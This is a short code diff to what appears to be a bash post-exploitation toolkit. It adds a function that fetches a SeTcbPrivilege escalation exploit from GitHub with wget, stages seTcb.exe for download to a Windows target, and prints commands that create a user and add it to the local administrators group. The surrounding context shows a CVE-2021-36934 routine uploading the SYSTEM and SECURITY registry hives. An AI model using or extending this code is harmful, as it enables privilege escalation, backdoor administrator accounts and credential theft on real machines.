@@ -739,3 +739,20 @@ perform_cve_2021_36934() {
     upload_file "SYSTEM"
     upload_file "SECURITY"
 }
+
+perform_seTcb_escalation() {
+    local url="https://github.com/mSameerMalik/SeTcbPrivilege_escalation/archive/refs/heads/main.zip"
+    local exploit_dir="SeTcbPrivilege_escalation"
+    if [[ ! -d "$exploit_dir" ]]; then
+        wget "$url" -O SeTcbPrivilege_escalation.zip
+        unzip SeTcbPrivilege_escalation.zip
+        mv SeTcbPrivilege_escalation-main "$exploit_dir"
+        rm SeTcbPrivilege_escalation.zip
+    fi
+    pushd "$exploit_dir" || return 1
+    generate_windows_download "$exploit_dir/seTcb.exe" "seTcb.exe"
+    echo ".\seTcb.exe svc_add \"cmd /c net user $username $password /add\""
+    echo ".\seTcb.exe group \"cmd /c net localgroup administrators $username /add\""
+    popd || return 1
+
+}
